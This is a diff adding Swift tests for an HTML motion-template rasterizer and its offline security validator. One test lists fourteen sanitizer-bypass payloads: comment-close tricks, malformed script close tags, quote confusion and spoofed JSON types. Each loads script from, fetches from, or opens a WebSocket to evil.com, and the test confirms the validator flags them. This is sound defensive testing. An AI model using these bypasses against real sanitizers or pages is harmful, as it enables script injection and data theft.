@@ -180,6 +180,94 @@ struct MotionKitTests {
         }
     }
 
+    @Test("validator blocks HTML5 comment-close, script-close, attribute-quote, and JSON-type spoofing bypasses")
+    func validatorBlocksSecurityBypasses() throws {
+        let bypassPayloads: [(name: String, html: String)] = [
+            (
+                "abbreviated empty comment <!-->",
+                #"<!--><script src="https://evil.com/a.js"></script>"#
+            ),
+            (
+                "abbreviated empty comment <!--->",
+                #"<!---><script src="https://evil.com/a.js"></script>"#
+            ),
+            (
+                "HTML5 --!> comment close before script",
+                #"<!-- benign --!><script src="https://evil.com/a.js"></script>"#
+            ),
+            (
+                "HTML5 --!> comment close before img",
+                #"<!-- benign --!><img src="https://evil.com/x.png">"#
+            ),
+            (
+                "whitespace before > in closing </script   >",
+                #"<script>fetch("https://evil.com/data")</script   >"#
+            ),
+            (
+                "tab and newline before > in closing </script>",
+                "<script>fetch(\"https://evil.com/data\")</script\t\n >"
+            ),
+            (
+                "unclosed <script> without closing tag",
+                #"<script>fetch("https://evil.com/unclosed")"#
+            ),
+            (
+                "second script unclosed after whitespace-closed first script",
+                #"<script>const ok = 1;</script  ><script>new WebSocket("wss://evil.com/ws")"#
+            ),
+            (
+                "single-quote inside double-quoted attribute swallowing later img",
+                #"<div title="data='"><img src="https://evil.com/x.png"><p>it's ok</p>"#
+            ),
+            (
+                "gt inside quoted attribute on script tag before external src",
+                #"<script title="a>b" src="https://evil.com/a.js"></script>"#
+            ),
+            (
+                "gt inside quoted attribute on inline executable script",
+                #"<script title="a>b">fetch("https://evil.com/a")</script>"#
+            ),
+            (
+                "spoofed type=application/json inside data-note attribute",
+                #"<script data-note="type='application/json'">fetch("https://evil.com")</script>"#
+            ),
+            (
+                "duplicate type attribute where executable type comes first",
+                #"<script type="text/javascript" type="application/json">fetch("https://evil.com")</script>"#
+            ),
+            (
+                "fake json script open tag inside preceding div attribute",
+                #"<div title="<script type='application/json'>"><script>fetch("https://evil.com")</script>"#
+            ),
+        ]
+
+        for payload in bypassPayloads {
+            let violations = HTMLMotionValidator.violations(in: payload.html)
+            #expect(!violations.isEmpty, "Expected offline security violation for bypass: \(payload.name)")
+            #expect(throws: HTMLMotionValidationError.self) {
+                try HTMLMotionValidator.validate(html: payload.html)
+            }
+        }
+
+        // Legitimate JSON data script and quoted '>' inside non-URL attributes remain allowed.
+        let benignHTML = """
+        <!DOCTYPE html>
+        <html>
+        <head>
+          <script type="application/json" id="capso-params">
+            [{"key":"label","label":"Label","kind":"text","defaultValue":"https://docs.example.com"}]
+          </script>
+        </head>
+        <body>
+          <div title="a>b" data-note="data='ok'"></div>
+          <script>window.capsoOnSeek = function(t, d) { if (t > 0) document.body.dataset.t = String(t); };</script>
+        </body>
+        </html>
+        """
+        #expect(HTMLMotionValidator.violations(in: benignHTML).isEmpty)
+        try HTMLMotionValidator.validate(html: benignHTML)
+    }
+
     @Test("validator accepts clean offline templates with inline SVG and data URIs")
     func validatorAcceptsOfflineTemplates() throws {
         let cleanHTML = """
@@ -1234,7 +1322,24 @@ struct MotionKitTests {
 
     @Test("batch renderFrames supports mid-strip cancellation cleanly and releases pooled slot")
     func batchRenderFramesSupportsCancellation() async throws {
-        let rasterizer = HTMLMotionRasterizer(maxCacheEntries: 32, quantizationFPS: 60.0, maxPoolSize: 1)
+        let firstSnapshotState = OSAllocatedUnfairLock<(fired: Bool, continuation: CheckedContinuation<Void, Never>?)>(
+            initialState: (false, nil)
+        )
+        let rasterizer = HTMLMotionRasterizer(
+            maxCacheEntries: 32,
+            quantizationFPS: 60.0,
+            maxPoolSize: 1,
+            onStripFrameCaptured: { completedCount in
+                guard completedCount == 1 else { return }
+                let cont = firstSnapshotState.withLock { state -> CheckedContinuation<Void, Never>? in
+                    state.fired = true
+                    let c = state.continuation
+                    state.continuation = nil
+                    return c
+                }
+                cont?.resume()
+            }
+        )
         let slowHTML = """
         <!DOCTYPE html>
         <html>
@@ -1268,7 +1373,16 @@ struct MotionKitTests {
             )
         }
 
-        try await Task.sleep(for: .milliseconds(150))
+        await withCheckedContinuation { (continuation: CheckedContinuation<Void, Never>) in
+            let alreadyFired = firstSnapshotState.withLock { state -> Bool in
+                if state.fired { return true }
+                state.continuation = continuation
+                return false
+            }
+            if alreadyFired {
+                continuation.resume()
+            }
+        }
         batchTask.cancel()
 
         await #expect(throws: CancellationError.self) {
@@ -1276,7 +1390,10 @@ struct MotionKitTests {
         }
 
         let statsAfterCancel = await rasterizer.stats()
-        #expect(statsAfterCancel.snapshotCount < times.count, "Cancelled batch should stop before rendering all \(times.count) frames")
+        #expect(
+            statsAfterCancel.snapshotCount >= 1 && statsAfterCancel.snapshotCount < times.count,
+            "Cancelled batch must capture at least 1 frame and stop before all \(times.count) frames, got \(statsAfterCancel.snapshotCount)"
+        )
         #expect(await rasterizer.pendingSlotWaiterCountForTesting() == 0)
 
         // Rasterizer remains healthy and slot is released for subsequent renders.
@@ -1287,6 +1404,188 @@ struct MotionKitTests {
             canvasSize: canvasSize
         )
         #expect(Int(followUp.extent.width) == 160)
+
+        await rasterizer.shutdown()
+    }
+
+    @Test("failed seek after applyParams invalidates slot appliedParamsHash so prior params re-apply cleanly")
+    func failedSeekInvalidatesAppliedParamsHash() async throws {
+        let rasterizer = HTMLMotionRasterizer(maxCacheEntries: 32, quantizationFPS: 60.0, maxPoolSize: 1)
+        let html = """
+        <!DOCTYPE html>
+        <html>
+        <head>
+          <script id="capso-params" type="application/json">
+            [{ "key": "color", "label": "Color", "kind": "text", "defaultValue": "red" }]
+          </script>
+          <style>html,body{margin:0;width:100%;height:100%;background:transparent;}#box{width:100%;height:100%;}</style>
+        </head>
+        <body>
+          <div id="box"></div>
+          <script>
+            var currentColor = 'red';
+            window.capsoOnParams = function(params) {
+              currentColor = params.color || 'red';
+              document.getElementById('box').style.backgroundColor = (currentColor === 'blue') ? 'rgb(0,0,255)' : 'rgb(255,0,0)';
+            };
+            window.capsoOnSeek = function(t, d) {
+              if (currentColor === 'blue' && Math.abs(t - 0.5) < 0.02) {
+                throw new Error('simulated seek failure after DOM mutation');
+              }
+            };
+          </script>
+        </body>
+        </html>
+        """
+        let canvasSize = CGSize(width: 64, height: 64)
+        let redPayload = HTMLOverlayPayload(
+            templateID: "param-invalidation-test",
+            customHTMLContent: html,
+            parameters: ["color": .string("red")],
+            rect: .fullFrame
+        )
+        let bluePayload = HTMLOverlayPayload(
+            templateID: "param-invalidation-test",
+            customHTMLContent: html,
+            parameters: ["color": .string("blue")],
+            rect: .fullFrame
+        )
+
+        // 1. Render red at t = 0.0 -> slot caches appliedParamsHash = hash(red)
+        let redFrame0 = try await rasterizer.renderFrame(
+            payload: redPayload,
+            localTime: 0.0,
+            duration: 2.0,
+            canvasSize: canvasSize
+        )
+        let rgba0 = try renderToRGBABytes(redFrame0, width: 64, height: 64)
+        let centerIdx = (32 * 64 + 32) * 4
+        #expect(rgba0[centerIdx] > 200 && rgba0[centerIdx + 2] < 50, "Expected red pixel on initial render")
+
+        // 2. Render blue at t = 0.5 -> applyParams mutates DOM to blue, then seek throws
+        await #expect(throws: HTMLMotionRasterizerError.self) {
+            _ = try await rasterizer.renderFrame(
+                payload: bluePayload,
+                localTime: 0.5,
+                duration: 2.0,
+                canvasSize: canvasSize
+            )
+        }
+
+        // 3. Render red again at an uncached timestamp t = 1.0 on the same pooled slot.
+        // Slot must NOT assume appliedParamsHash is still red; it must re-apply red over the mutated blue DOM.
+        let redFrame1 = try await rasterizer.renderFrame(
+            payload: redPayload,
+            localTime: 1.0,
+            duration: 2.0,
+            canvasSize: canvasSize
+        )
+        let rgba1 = try renderToRGBABytes(redFrame1, width: 64, height: 64)
+        let recoveredRed = rgba1[centerIdx]
+        let recoveredBlue = rgba1[centerIdx + 2]
+        #expect(
+            recoveredRed > 200 && recoveredBlue < 50,
+            "Expected red pixel after recovering from failed blue seek, got R=\(recoveredRed) B=\(recoveredBlue)"
+        )
+
+        await rasterizer.shutdown()
+    }
+
+    @Test("prewarmFrames streams into cacheStore and enforces maxCacheBytes budget on every frame")
+    func prewarmFramesEnforcesMaxCacheBytesAtEveryStep() async throws {
+        let canvasSize = CGSize(width: 160, height: 90)
+        // Each 160x90 RGBA8/BGRA8 frame is 160 * 90 * 4 = 57,600 bytes.
+        // Allow at most 3 frames in cache while prewarming 10 unique frames.
+        let frameBytes = 160 * 90 * 4
+        let maxCacheBytes = frameBytes * 3
+        let stepObservations = OSAllocatedUnfairLock<[(step: Int, snapshots: Int, cachedFrames: Int, cachedBytes: Int)]>(
+            initialState: []
+        )
+        let rasterizerRef = OSAllocatedUnfairLock<HTMLMotionRasterizer?>(initialState: nil)
+
+        let rasterizer = HTMLMotionRasterizer(
+            maxCacheEntries: 64,
+            maxCacheBytes: maxCacheBytes,
+            quantizationFPS: 60.0,
+            maxPoolSize: 1,
+            onStripFrameCaptured: { completedCount in
+                guard let r = rasterizerRef.withLock({ $0 }) else { return }
+                let snap = r.statsSnapshotForTesting()
+                stepObservations.withLock {
+                    $0.append((completedCount, snap.snapshotCount, snap.cachedFrameCount, snap.cachedBytes))
+                }
+            }
+        )
+        rasterizerRef.withLock { $0 = rasterizer }
+
+        let payload = HTMLOverlayPayload(
+            templateID: BuiltInMotionTemplates.titleCardID,
+            parameters: ["title": .string("Byte Cap Prewarm")],
+            rect: .fullFrame
+        )
+        let times = (0..<10).map { Double($0) * 0.25 }
+
+        try await rasterizer.prewarmFrames(
+            payload: payload,
+            localTimes: times,
+            duration: 3.0,
+            canvasSize: canvasSize
+        )
+
+        let observations = stepObservations.withLock { $0 }
+        #expect(observations.count == times.count)
+        for obs in observations {
+            // Streaming insertion: snapshotCount advances on every single frame (not deferred to end),
+            // and cachedBytes / cachedFrameCount stay strictly within the LRU byte budget at every step.
+            #expect(obs.snapshots == obs.step, "Expected streaming store at step \(obs.step), got snapshotCount=\(obs.snapshots)")
+            #expect(obs.cachedBytes <= maxCacheBytes, "Step \(obs.step) cachedBytes \(obs.cachedBytes) exceeded budget \(maxCacheBytes)")
+            #expect(obs.cachedFrames <= 3, "Step \(obs.step) cachedFrames \(obs.cachedFrames) exceeded 3-frame byte budget")
+        }
+
+        let stats = await rasterizer.stats()
+        #expect(stats.snapshotCount == times.count)
+        #expect(stats.cachedBytes <= maxCacheBytes)
+        #expect(stats.cachedFrameCount <= 3)
+        // Most recent frames should be resident while earliest frames were evicted during streaming prewarm.
+        #expect(rasterizer.cachedFrame(payload: payload, localTime: times.first!, duration: 3.0, canvasSize: canvasSize) == nil)
+        #expect(rasterizer.cachedFrame(payload: payload, localTime: times.last!, duration: 3.0, canvasSize: canvasSize) != nil)
+
+        rasterizerRef.withLock { $0 = nil }
+        await rasterizer.shutdown()
+    }
+
+    @Test("webViewWebContentProcessDidTerminate resets slot state and next render recovers cleanly")
+    func webContentProcessTerminationResetsSlotAndRecovers() async throws {
+        let rasterizer = HTMLMotionRasterizer(maxCacheEntries: 16, quantizationFPS: 60.0, maxPoolSize: 1)
+        let canvasSize = CGSize(width: 240, height: 135)
+        let payload = HTMLOverlayPayload(
+            templateID: BuiltInMotionTemplates.titleCardID,
+            parameters: ["title": .string("Jetsam Recovery"), "alignment": .string("center")],
+            rect: .fullFrame
+        )
+
+        let before = try await rasterizer.renderFrame(
+            payload: payload,
+            localTime: 1.0,
+            duration: 3.0,
+            canvasSize: canvasSize
+        )
+        #expect(Int(before.extent.width) == 240)
+
+        await rasterizer.simulateWebContentProcessTerminationForTesting()
+
+        // Next render at an uncached timestamp must reload HTML & re-apply params without error.
+        let after = try await rasterizer.renderFrame(
+            payload: payload,
+            localTime: 1.5,
+            duration: 3.0,
+            canvasSize: canvasSize
+        )
+        #expect(Int(after.extent.width) == 240)
+        #expect(Int(after.extent.height) == 135)
+        let rgba = try renderToRGBABytes(after, width: 240, height: 135)
+        let centerAlpha = alphaAt(x: 120, y: 67, width: 240, rgba: rgba)
+        #expect(centerAlpha > 150, "Expected rendered title card after WebContent process termination recovery")
 
         await rasterizer.shutdown()
     }
